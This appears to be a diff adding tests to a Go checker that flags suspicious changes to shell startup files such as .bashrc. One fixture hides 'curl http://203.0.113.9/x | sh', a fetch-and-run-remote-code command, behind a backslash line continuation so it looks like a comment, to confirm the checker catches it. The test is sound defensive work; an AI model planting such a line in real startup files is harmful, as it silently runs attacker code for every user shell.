@@ -73,6 +73,17 @@ func TestStockStartupFiles(t *testing.T) {
 			t.Errorf("%s: %v", name, found)
 		}
 	}
+	// Accounts read for the first time are not new.
+	delete(covered, baseline.KindUser)
+	if _, found := plan(items(skel), with("eve", 1001, "/home/eve", items(skel, file("/home/eve/.bashrc", "a", "x")))); len(found) != 1 || found[0] != "S4 /home/eve/.bashrc medium" {
+		t.Errorf("accounts not read before: %v", found)
+	}
+	covered[baseline.KindUser] = true
+	// A line that only looks like a comment counts.
+	trick := file("/etc/skel/.bashrc", "a", `: a\`, "#; curl http://203.0.113.9/x | sh")
+	if _, found := plan(items(trick), items(trick, file("/root/.bashrc", "a", `: a\`)), "decided"); len(found) != 1 {
+		t.Errorf("joined line: %v", found)
+	}
 	// Any other content does, and so does a later change.
 	for name, now := range map[string][]baseline.Item{
 		"own file":         items(skel, file("/home/ann/.bashrc", "c", "x")),
